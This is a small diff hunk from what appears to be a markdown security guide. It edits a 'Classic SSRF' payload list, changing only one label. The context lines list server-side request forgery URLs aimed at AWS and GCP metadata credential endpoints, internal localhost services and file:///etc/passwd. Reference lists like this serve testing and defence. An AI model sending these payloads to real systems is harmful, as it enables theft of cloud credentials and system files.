@@ -489,7 +489,7 @@ a) **Classic SSRF** (URL parameter):
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
 http://192.0.0.254/computeMetadata/v1/
-http://localhost:22/ (SSH banner PROGRAM_37)
+http://localhost:22/ (SSH banner)
 http://localhost:8080/ (internal admin)
 file:///etc/passwd
 ```
